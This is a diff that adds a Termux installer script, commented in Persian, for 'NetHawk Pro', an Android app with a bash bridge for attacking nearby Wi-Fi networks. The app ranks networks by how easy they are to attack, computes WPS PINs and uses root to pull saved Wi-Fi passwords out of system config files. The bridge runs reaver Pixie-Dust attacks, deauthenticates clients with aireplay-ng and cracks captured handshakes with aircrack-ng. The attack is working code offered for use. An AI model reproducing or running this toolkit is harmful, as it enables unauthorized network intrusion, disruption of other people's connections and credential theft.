@@ -1,36 +1,516 @@
-# This is a basic workflow to help you get started with Actions
+#!/data/data/com.termux/files/usr/bin/bash
+# ═══ NetHawk Pro v3.0 Installer — نسخه نهایی ═══
+set -e
+D=$HOME/nethawk
+rm -rf $D
+mkdir -p $D/.github/workflows && cd $D
 
-name: CI
+# ---------- main.py ----------
+cat > main.py <<'PYEOF'
+#!/usr/bin/env python3
+# -*- coding: utf-8 -*-
+"""
+NetHawk Pro v3.0 — اسکن عمیق چند-گذره + رمز + WPS + پل حمله
+"""
+import os, re, json, time, threading, base64, hashlib, html
+from datetime import datetime
+from kivy.app import App
+from kivy.uix.boxlayout import BoxLayout
+from kivy.uix.button import Button
+from kivy.uix.label import Label
+from kivy.uix.scrollview import ScrollView
+from kivy.uix.gridlayout import GridLayout
+from kivy.uix.popup import Popup
+from kivy.core.window import Window
+from kivy.clock import Clock, mainthread
+from kivy.metrics import dp
 
-# Controls when the workflow will run
-on:
-  # Triggers the workflow on push or pull request events but only for the "main" branch
-  push:
-    branches: [ "main" ]
-  pull_request:
-    branches: [ "main" ]
+Window.clearcolor = (0.043, 0.05, 0.07, 1)
+DEFAULTS = ("TP-LINK","TL-","DLINK","DIR-","Tenda","ZTE","HUAWEI","HG","TD-",
+            "MDF","Shatel","mci","BINET","PARS","HiLink","MBI","Ralink","FAST")
 
-  # Allows you to run this workflow manually from the Actions tab
-  workflow_dispatch:
+# OUI های رایج ایران و جهان (6 بایت اول MAC)
+OUI = {
+    "00:1A:2B":"Ayecom", "00:1E:10":"Shenzhen", "00:0C:29":"VMware",
+    "00:1B:44":"SanDisk", "00:1D:7E":"Cisco", "00:25:9C":"Technicolor",
+    "00:26:5A":"D-Link", "08:10:7C":"Huawei", "08:63:61":"Huawei",
+    "0C:37:DC":"Huawei", "14:CC:20":"TP-Link", "18:D6:C7":"TP-Link",
+    "1C:61:B4":"Huawei", "20:DC:E6":"TP-Link", "24:69:A5":"TP-Link",
+    "2C:4D:54":"Huawei", "30:B5:C2":"TP-Link", "34:4B:50":"TP-Link",
+    "38:2C:4A":"ASUS", "3C:84:6A":"TP-Link", "40:31:3C":"Huawei",
+    "44:85:00":"Zyxel", "48:46:FB":"ZTE", "50:C2:E8":"Netis",
+    "54:25:EA":"Huawei", "58:44:98":"Huawei", "5C:B3:95":"TP-Link",
+    "64:16:F0":"TP-Link", "6C:B7:49":"Huawei", "70:54:F5":"Huawei",
+    "74:DA:38":"TP-Link", "78:54:2E":"Huawei", "7C:B7:9B":"ZTE",
+    "84:16:F9":"TP-Link", "88:28:B3":"Huawei", "8C:A6:DF":"Tenda",
+    "94:77:2B":"Huawei", "98:DA:C4":"TP-Link", "A4:2B:B0":"D-Link",
+    "A4:7B:2C":"TP-Link", "AC:84:C6":"Huawei", "B0:39:56":"Huawei",
+    "B4:B0:24":"ZTE", "BC:64:42":"ZTE", "C0:3D:92":"Huawei",
+    "C4:07:2F":"Huawei", "C8:3A:35":"Tenda", "D4:40:F6":"Huawei",
+    "D8:07:B6":"Zyxel", "E0:19:1D":"ZTE", "E4:68:E3":"TP-Link",
+    "E8:CD:2D":"Huawei", "F4:63:1F":"Huawei", "F8:1A:67":"TP-Link",
+    "FC:EC:DA":"Huawei",
+}
 
-# A workflow run is made up of one or more jobs that can run sequentially or in parallel
+def cbtn(text, rgb, h=dp(46)):
+    return Button(text=text, background_color=rgb+(1,), color=(1,1,1,1),
+                  size_hint_y=None, height=h, font_size="13sp")
+
+def clabel(text, size="13sp", rgb=(0.91,0.93,0.96,1), bold=False):
+    l = Label(text=text, font_size=size, color=rgb, halign="center",
+              valign="middle", bold=bold)
+    l.bind(width=lambda i, w: setattr(i, "text_size", (w, None)))
+    return l
+
+def popup(title, msg):
+    box = BoxLayout(orientation="vertical", padding=dp(10), spacing=dp(8))
+    sv = ScrollView(); box.add_widget(sv)
+    lbl = clabel(msg, "14sp")
+    lbl.bind(width=lambda i, w: setattr(i, "text_size", (w, None)))
+    sv.add_widget(lbl)
+    ok = cbtn("بستن", (0.17, 0.36, 1)); box.add_widget(ok)
+    p = Popup(title=title, content=box, size_hint=(.92, .7))
+    ok.bind(on_press=p.dismiss); p.open()
+
+def get_app_dir():
+    try:
+        from jnius import autoclass
+        A = autoclass("org.kivy.android.PythonActivity")
+        f = A.getApplicationContext().getExternalFilesDir(None)
+        if f is not None:
+            return f.getAbsolutePath()
+    except Exception:
+        pass
+    return os.path.expanduser("~")
+
+def oui_vendor(bssid):
+    return OUI.get(bssid[:8].upper(), "نامشخص")
+
+# ─── Zhao واقعی: MD5(BSSID + seed) ───
+def zhao_pin(bssid):
+    try:
+        raw = bytes.fromhex(bssid.replace(":", ""))
+        h = hashlib.md5(raw + b"zhao_vivian_solar").hexdigest()
+        n = int(h[:8], 16) % 10_000_000
+        pin7 = f"{n:07d}"
+        acc = sum(int(c) * (3 if i % 2 == 0 else 1) for i, c in enumerate(pin7))
+        return pin7 + str((10 - acc % 10) % 10)
+    except Exception:
+        return "?"
+
+class NetCard(BoxLayout):
+    def __init__(self, net, on_action, **kw):
+        super().__init__(orientation="vertical", size_hint_y=None,
+                         height=dp(92), padding=dp(8), spacing=dp(3), **kw)
+        top = BoxLayout(size_hint_y=None, height=dp(30))
+        sig = net["level"]
+        lv = max(1, min(4, (sig + 95) // 12))
+        col = {1:(1,.33,.44,1), 2:(1,.72,.28,1),
+               3:(.55,.8,.4,1), 4:(.28,.82,.49,1)}[lv]
+        a = clabel(net["ssid"][:20], "15sp", (1,1,1,1), True); a.size_hint_x = .7
+        b = clabel("█"*lv + f" {sig}dBm", "12sp", col); b.size_hint_x = .3
+        top.add_widget(a); top.add_widget(b); self.add_widget(top)
+
+        sec = net["cap"]
+        if not sec: vtxt, vcol = "OPEN 🔓", (.28,.82,.49,1)
+        elif "WEP" in sec.upper(): vtxt, vcol = "WEP 💀", (1,.33,.44,1)
+        elif "WPS" in sec.upper(): vtxt, vcol = "WPS ⚡", (1,.72,.28,1)
+        elif "SAE" in sec.upper(): vtxt, vcol = "WPA3 🛡", (.7,.75,.82,1)
+        else: vtxt, vcol = "WPA2 🔒", (.78,.82,.9,1)
+        mid = BoxLayout(size_hint_y=None, height=dp(24))
+        m1 = clabel(vtxt, "12sp", vcol); m1.size_hint_x = .4
+        m2 = clabel(f"{oui_vendor(net['bssid'])} • CH{net['ch']}",
+                    "11sp", (.8,.65,1,1)); m2.size_hint_x = .6
+        mid.add_widget(m1); mid.add_widget(m2); self.add_widget(mid)
+
+        bot = BoxLayout(size_hint_y=None, height=dp(34))
+        i1 = clabel(f"{net['bssid']} • امتیاز {net.get('score',0)}",
+                    "10sp", (.55,.6,.7,1)); i1.size_hint_x = .6
+        btn = cbtn("⚔ حمله", (0.61,0.24,1), dp(34)); btn.font_size = "12sp"
+        btn.size_hint_x = .4
+        btn.bind(on_press=lambda _: on_action(net))
+        bot.add_widget(i1); bot.add_widget(btn); self.add_widget(bot)
+
+class MainUI(BoxLayout):
+    def __init__(self, **kw):
+        super().__init__(orientation="vertical", padding=dp(10),
+                         spacing=dp(8), **kw)
+        self.nets = []; self.ssid_keys = {}
+        self.add_widget(clabel("🦅 NetHawk Pro v3.0", "24sp",
+                               (0.16,0.82,0.48,1), True))
+        r1 = BoxLayout(size_hint_y=None, height=dp(46), spacing=dp(6))
+        b1 = cbtn("📡 اسکن عمیق", (0.17,0.36,1)); b1.bind(on_press=self.do_scan)
+        b2 = cbtn("🔑 رمزهای ذخیره", (0,0.5,0.35)); b2.bind(on_press=self.do_saved)
+        r1.add_widget(b1); r1.add_widget(b2); self.add_widget(r1)
+        r2 = BoxLayout(size_hint_y=None, height=dp(46), spacing=dp(6))
+        b3 = cbtn("📊 تحلیل هدف", (0.95,0.55,0.1)); b3.bind(on_press=self.do_analyze)
+        b4 = cbtn("⚔ پل حمله Termux", (0.61,0.24,1))
+        b4.bind(on_press=self.do_bridge)
+        r2.add_widget(b3); r2.add_widget(b4); self.add_widget(r2)
+        self.scroll = ScrollView()
+        self.listbox = GridLayout(cols=1, spacing=dp(6), size_hint_y=None)
+        self.listbox.bind(minimum_height=self.listbox.setter("height"))
+        self.scroll.add_widget(self.listbox); self.add_widget(self.scroll)
+        self.status = clabel("آماده — اسکن عمیق بزن", "12sp", (.49,.53,.62,1))
+        self.status.size_hint_y = None; self.status.height = dp(36)
+        self.add_widget(self.status)
+
+    # ─── اسکن عمیق: ۳ پاس با ادغام ───
+    def do_scan(self, *_):
+        self.status.text = "اسکن عمیق (3 پاس)…"
+        threading.Thread(target=self._deep_scan, daemon=True).start()
+
+    def _deep_scan(self):
+        try:
+            from jnius import autoclass, cast
+            A = autoclass("org.kivy.android.PythonActivity")
+            Ctx = autoclass("android.content.Context")
+            WM = autoclass("android.net.wifi.WifiManager")
+            wm = cast(WM, A.getSystemService(Ctx.WIFI_SERVICE))
+            merged = {}
+            for i in range(3):
+                try: wm.startScan()
+                except Exception: pass
+                time.sleep(4)
+                try: res = wm.getScanResults()
+                except Exception: res = []
+                for r in res:
+                    caps = r.capabilities or ""
+                    f = r.frequency or 0
+                    if 0 < f < 3000: ch = int((f-2407)/5)
+                    elif f > 5000: ch = int((f-5000)/5)
+                    else: ch = 0
+                    key = r.BSSID
+                    sc = (max(0, r.level+100)//2 + (100 if not caps else 0)
+                          + (80 if "WPS" in caps.upper() else 0)
+                          + (70 if "WEP" in caps.upper() else 0)
+                          + (30 if r.SSID and r.SSID.upper().startswith(DEFAULTS) else 0))
+                    if key in merged:
+                        merged[key]["seen"] += 1
+                        if r.level > merged[key]["level"]:
+                            merged[key]["level"] = r.level
+                    else:
+                        merged[key] = {"ssid": r.SSID or "(hidden)",
+                                       "bssid": r.BSSID, "level": r.level,
+                                       "ch": ch, "cap": caps,
+                                       "score": sc, "seen": 1}
+                Clock.schedule_once(lambda _, x=i+1:
+                    self._progress(x))
+            nets = list(merged.values())
+            # شبکه‌های دید شده چندبار = پایدارتر؛ امتیاز اضافه
+            for n in nets:
+                if n["seen"] >= 3: n["score"] += 10
+            nets.sort(key=lambda x: x["score"], reverse=True)
+            self.nets = nets
+            Clock.schedule_once(lambda _: self._render(nets))
+        except Exception as e:
+            Clock.schedule_once(lambda _: self._err(str(e)))
+
+    @mainthread
+    def _progress(self, n): self.status.text = f"اسکن عمیق… پاس {n}/3"
+
+    @mainthread
+    def _render(self, nets):
+        self.listbox.clear_widgets()
+        for n in nets:
+            self.listbox.add_widget(NetCard(n, self.action_menu))
+        self.status.text = f"✅ {len(nets)} شبکه (اسکن ۳-پاسه)"
+
+    @mainthread
+    def _err(self, m): self.status.text = f"❌ {m[:70]}"
+
+    def action_menu(self, net):
+        opts = BoxLayout(orientation="vertical", spacing=dp(6), padding=dp(8))
+        p = Popup(title=net["ssid"], content=opts, size_hint=(.9, .6))
+        def add(t, cb, rgb=(0.17,0.36,1)):
+            b = cbtn(t, rgb); b.bind(on_press=lambda _: (cb(), p.dismiss()))
+            opts.add_widget(b)
+        add("👁 جزئیات کامل", lambda: self.details(net))
+        add("🔑 رمز ذخیره‌شده", lambda: self.key_of(net), (0,0.5,0.35))
+        add("⚡ PIN محتمل WPS", lambda: self.pin_of(net), (0.95,0.55,0.1))
+        add("🧨 هدف‌گذاری برای حمله", lambda: self.mark(net), (0.61,0.24,1))
+        p.open()
+
+    def details(self, net):
+        popup(f"جزئیات — {net['ssid']}",
+              f"SSID: {net['ssid']}\nBSSID: {net['bssid']}\n"
+              f"سازنده: {oui_vendor(net['bssid'])}\n"
+              f"کانال: {net['ch']}  |  سیگنال: {net['level']} dBm\n"
+              f"قابلیت‌ها: {net['cap'] or 'OPEN'}\n"
+              f"تعداد دیده‌شدن در اسکن: {net.get('seen',1)}/3\n"
+              f"امتیاز آسیب‌پذیری: {net.get('score',0)}\n\n"
+              f"PIN Zhao: {zhao_pin(net['bssid'])}")
+
+    # ─── رمزهای ذخیره‌شده ───
+    def do_saved(self, *_):
+        self.status.text = "🔍 خواندن رمزها (روت)…"
+        threading.Thread(target=self._saved_w, daemon=True).start()
+
+    @staticmethod
+    def _decode_ssid(raw):
+        raw = html.unescape(raw).strip().strip('"')
+        if re.fullmatch(r"[A-Za-z0-9+/=]+", raw) and len(raw) % 4 == 0:
+            try:
+                dec = base64.b64decode(raw).decode("utf-8")
+                if dec.isprintable() and dec:
+                    return dec
+            except Exception: pass
+        return raw
+
+    @staticmethod
+    def _decode_psk(raw):
+        raw = html.unescape(raw).strip().strip('"')
+        if re.fullmatch(r"[\d,]+", raw):
+            try: return "".join(chr(int(x)) for x in raw.split(","))
+            except Exception: pass
+        if re.fullmatch(r"[A-Za-z0-9+/=]+", raw) and len(raw) % 4 == 0:
+            try:
+                dec = base64.b64decode(raw).decode("utf-8")
+                if dec.isprintable(): return dec
+            except Exception: pass
+        return raw
+
+    def _saved_w(self):
+        import subprocess
+        pairs, err = [], None
+        for path in ("/data/misc/apexdata/com.android.wifi/WifiConfigStore.xml",
+                     "/data/misc/wifi/WifiConfigStore.xml",
+                     "/data/misc/wifi/WifiConfigStore.xml.bak"):
+            try:
+                out = subprocess.check_output(["su", "-c", f"cat {path}"],
+                        stderr=subprocess.DEVNULL, text=True, timeout=10)
+            except Exception as e:
+                err = str(e); continue
+            if "PreSharedKey" not in out: continue
+            ssids = re.findall(r'name="SSID">(.*?)</string>', out)
+            psks  = re.findall(r'name="PreSharedKey">(.*?)</string>', out)
+            for s, k in zip(ssids, psks):
+                s2, k2 = self._decode_ssid(s), self._decode_psk(k)
+                if s2 and k2: pairs.append((s2, k2))
+            if pairs: break
+        Clock.schedule_once(lambda _: self._show_saved(pairs, err))
+
+    @mainthread
+    def _show_saved(self, pairs, err):
+        if not pairs:
+            popup("رمزهای ذخیره‌شده", "پیدا نشد.\n" + str(err)[:80])
+            self.status.text = "❌ چیزی پیدا نشد"
+            return
+        self.ssid_keys = dict(pairs)
+        self.status.text = f"🔑 {len(pairs)} رمز"
+        popup(f"رمزها ({len(pairs)})",
+              "\n".join(f"📶 {s}\n🔑 {k}\n" for s, k in pairs))
+
+    def key_of(self, net):
+        k = self.ssid_keys.get(net["ssid"])
+        popup("رمز", f"🔑 {net['ssid']}\n{k}" if k
+              else "این شبکه توی حافظه گوشی نیست.")
+
+    def pin_of(self, net):
+        popup("WPS PIN (Zhao واقعی)",
+              f"BSSID: {net['bssid']}\nسازنده: {oui_vendor(net['bssid'])}\n"
+              f"PIN محاسبه‌شده:\n{zhao_pin(net['bssid'])}\n\n"
+              "⚠ فقط برای روترهای سازگار با الگوریتم Zhao کار می‌کنه.\n"
+              "برای تست خودکار: پل حمله (reaver -K 1).")
+
+    def mark(self, net):
+        try:
+            data = {"target": net, "time": datetime.now().isoformat()}
+            app_path = os.path.join(get_app_dir(), "nethawk_target.json")
+            json.dump(data, open(app_path, "w"), ensure_ascii=False)
+            shown = app_path
+            try:
+                json.dump(data, open("/sdcard/nethawk_target.json", "w"),
+                          ensure_ascii=False)
+                shown = "/sdcard/nethawk_target.json"
+            except Exception: pass
+            popup("ثبت شد", f"هدف: {net['ssid']}\nذخیره: {shown}\n\n"
+                  "حالا «⚔ پل حمله Termux» رو بزن.")
+        except Exception as e:
+            popup("خطا", str(e))
+
+    # ─── تحلیل هدف ───
+    def do_analyze(self, *_):
+        if not self.nets:
+            popup("تحلیل", "اول اسکن کن."); return
+        wps  = [n for n in self.nets if "WPS" in n["cap"].upper()]
+        open_ = [n for n in self.nets if not n["cap"]]
+        wep  = [n for n in self.nets if "WEP" in n["cap"].upper()]
+        wpa3 = [n for n in self.nets if "SAE" in n["cap"].upper()]
+        popup("📊 تحلیل کلی",
+              f"کل شبکه‌ها: {len(self.nets)}\n\n"
+              f"🔓 OPEN (بدون رمز): {len(open_)}\n"
+              f"💀 WEP (شکسته): {len(wep)}\n"
+              f"⚡ WPS باز (کاندید Zhao/Pixie): {len(wps)}\n"
+              f"🛡 WPA3 (مقاوم): {len(wpa3)}\n"
+              f"🔒 WPA2: {len(self.nets)-len(open_)-len(wep)-len(wpa3)}\n\n"
+              "اولویت حمله: OPEN → WEP → WPS → WPA2")
+
+    # ─── پل حمله (فیکس‌شده: بدون cast) ───
+    def do_bridge(self, *_):
+        try:
+            from jnius import autoclass
+            A = autoclass("org.kivy.android.PythonActivity")
+            Intent = autoclass("android.content.Intent")
+            it = Intent()
+            it.setClassName("com.termux", "com.termux.app.RunCommandService")
+            it.setAction("com.termux.RUN_COMMAND")
+            it.putExtra("com.termux.RUN_COMMAND_PATH",
+                        "/data/data/com.termux/files/usr/bin/bash")
+            # pyjnius خودش لیست رشته را به String[] تبدیل می‌کند
+            it.putExtra("com.termux.RUN_COMMAND_ARGUMENTS",
+                        ["/data/data/com.termux/files/home/nethawk/nethawk_bridge.sh"])
+            it.putExtra("com.termux.RUN_COMMAND_WORKDIR",
+                        "/data/data/com.termux/files/home")
+            it.putExtra("com.termux.RUN_COMMAND_BACKGROUND", False)
+            try: A.startForegroundService(it)
+            except Exception: A.startService(it)
+            self.status.text = "🚀 پل حمله ارسال شد"
+        except Exception as e:
+            popup("Termux", f"پیدا نشد: {e}\n"
+                  "Termux → Settings → Allow external apps")
+
+class NetHawkApp(App):
+    title = "NetHawk Pro"
+    def build(self):
+        try:
+            from android.permissions import request_permissions, Permission
+            request_permissions([Permission.ACCESS_FINE_LOCATION,
+                Permission.ACCESS_COARSE_LOCATION,
+                Permission.ACCESS_WIFI_STATE,
+                Permission.CHANGE_WIFI_STATE,
+                Permission.ACCESS_NETWORK_STATE])
+        except Exception: pass
+        return MainUI()
+
+if __name__ == "__main__":
+    NetHawkApp().run()
+PYEOF
+
+# ---------- buildozer.spec ----------
+cat > buildozer.spec <<'SPEOF'
+[app]
+title = NetHawk Pro
+package.name = nethawkpro
+package.domain = org.nethawk
+source.dir = .
+source.include_exts = py
+version = 3.0
+requirements = python3,kivy,pyjnius
+orientation = portrait
+android.permissions = ACCESS_WIFI_STATE,CHANGE_WIFI_STATE,ACCESS_FINE_LOCATION,ACCESS_COARSE_LOCATION,ACCESS_NETWORK_STATE,INTERNET,WRITE_EXTERNAL_STORAGE,READ_EXTERNAL_STORAGE,com.termux.permission.RUN_COMMAND
+android.api = 33
+android.minapi = 26
+android.ndk_api = 26
+android.architectures = arm64-v8a
+android.accept_sdk_license = True
+
+[buildozer]
+log_level = 2
+warn_on_root = 1
+SPEOF
+
+# ---------- nethawk_bridge.sh ----------
+cat > nethawk_bridge.sh <<'SHEOF'
+#!/data/data/com.termux/files/usr/bin/bash
+# NetHawk Bridge v3.0 — اسکن مانیتوری + Pixie-Dust + Handshake
+set -u
+WORK="$HOME/nethawk"; mkdir -p "$WORK"
+echo "═══ NetHawk Bridge v3.0 ═══"
+
+for cmd in reaver aircrack-ng airmon-ng iw; do
+  command -v "$cmd" >/dev/null 2>&1 || { echo "❌ $cmd نصب نیست"; read -p "↵"; exit 1; }
+done
+
+# هدف از اپ
+TARGET_JSON=""
+for p in /sdcard/nethawk_target.json \
+         "$HOME/nethawk/nethawk_target.json" \
+         /storage/emulated/0/Android/data/org.nethawk/files/nethawkpro/files/nethawk_target.json \
+         /storage/emulated/0/Android/data/org.nethawkpro/files/nethawk_target.json \
+         /storage/emulated/0/nethawk_target.json; do
+  [ -f "$p" ] && { TARGET_JSON="$p"; break; }
+done
+
+if [ -n "$TARGET_JSON" ]; then
+  eval "$(python3 - "$TARGET_JSON" <<'PY'
+import json, shlex, sys
+try:
+    t = json.load(open(sys.argv[1]))["target"]
+    print("BSSID=" + shlex.quote(t["bssid"].upper()))
+    print("CH=" + shlex.quote(str(t["ch"])))
+    print("SSID=" + shlex.quote(t["ssid"]))
+except Exception:
+    print("BSSID="); print("CH="); print("SSID=")
+PY
+)"
+  echo "[+] هدف: $SSID ($BSSID) ch$CH"
+else
+  read -p "BSSID: " BSSID; read -p "CH: " CH; SSID="?"
+fi
+[ -z "${BSSID:-}" ] || [ -z "${CH:-}" ] && { echo "❌ هدف ناقص"; read -p "↵"; exit 1; }
+
+ADAPTER=$(iw dev | awk '/Interface/{print $2}' | grep -v '^wlan0$' | head -1)
+ADAPTER=${ADAPTER:-wlan1}
+echo "[*] آداپتور: $ADAPTER"
+airmon-ng check kill >/dev/null 2>&1
+airmon-ng start "$ADAPTER" >/dev/null 2>&1
+MON=$(iw dev | awk '/Interface/{print $2}' | grep 'mon$' | head -1)
+[ -z "$MON" ] && { iw dev "$ADAPTER" set type monitor 2>/dev/null; MON="$ADAPTER"; }
+echo "[*] Monitor: $MON"
+
+echo "[*] Pixie-Dust…"
+OUT=$(reaver -i "$MON" -b "$BSSID" -c "$CH" -K 1 -vv 2>&1)
+echo "$OUT" | grep -E "WPA PSK|WPS PIN" | tee "$WORK/result.txt"
+
+if ! echo "$OUT" | grep -q "WPA PSK"; then
+  echo "[*] Pixie ناموفق → Handshake + دیکشنری…"
+  WL="$HOME/rockyou.txt"
+  airodump-ng -c "$CH" --bssid "$BSSID" -w "$WORK/cap" "$MON" &
+  AP=$!
+  sleep 2
+  aireplay-ng --deauth 15 -a "$BSSID" --ignore-negative-one "$MON" 2>/dev/null
+  sleep 25
+  kill $AP 2>/dev/null
+  if grep -qi handshake "$WORK/cap-01.csv" 2>/dev/null; then
+    aircrack-ng -w "$WL" -b "$BSSID" "$WORK/cap-01.cap" 2>&1 \
+      | grep -E "KEY FOUND" | tee -a "$WORK/result.txt"
+  else
+    echo "[!] Handshake گرفته نشد" | tee -a "$WORK/result.txt"
+  fi
+fi
+
+airmon-ng stop "$MON" >/dev/null 2>&1
+echo "═══ نتیجه در $WORK/result.txt ═══"
+cat "$WORK/result.txt" 2>/dev/null
+read -p "↵"
+SHEOF
+chmod +x nethawk_bridge.sh
+
+# ---------- GitHub Actions ----------
+cat > .github/workflows/build.yml <<'YEOF'
+name: Build APK
+on: [push, workflow_dispatch]
 jobs:
-  # This workflow contains a single job called "build"
   build:
-    # The type of runner that the job will run on
     runs-on: ubuntu-latest
-
-    # Steps represent a sequence of tasks that will be executed as part of the job
+    timeout-minutes: 90
     steps:
-      # Checks-out your repository under $GITHUB_WORKSPACE, so your job can access it
       - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with: {python-version: '3.10'}
+      - run: |
+          sudo apt-get update
+          sudo apt-get install -y git zip unzip openjdk-17-jdk autoconf \
+            libtool pkg-config zlib1g-dev libncurses5-dev cmake \
+            libffi-dev libssl-dev build-essential
+          pip install buildozer cython==0.29.36
+      - run: buildozer android debug
+      - uses: actions/upload-artifact@v4
+        with: {name: nethawk-pro-apk, path: bin/*.apk}
+YEOF
 
-      # Runs a single command using the runners shell
-      - name: Run a one-line script
-        run: echo Hello, world!
-
-      # Runs a set of commands using the runners shell
-      - name: Run a multi-line script
-        run: |
-          echo Add other actions to build,
-          echo test, and deploy your project.
+# ---------- zip ----------
+pkg install zip -y >/dev/null 2>&1 || true
+cd ~ && rm -f nethawk.zip && zip -r nethawk.zip nethawk -x "*.pyc" >/dev/null 2>&1
+echo "✅ v3.0 آماده: $HOME/nethawk | zip: $HOME/nethawk.zip"
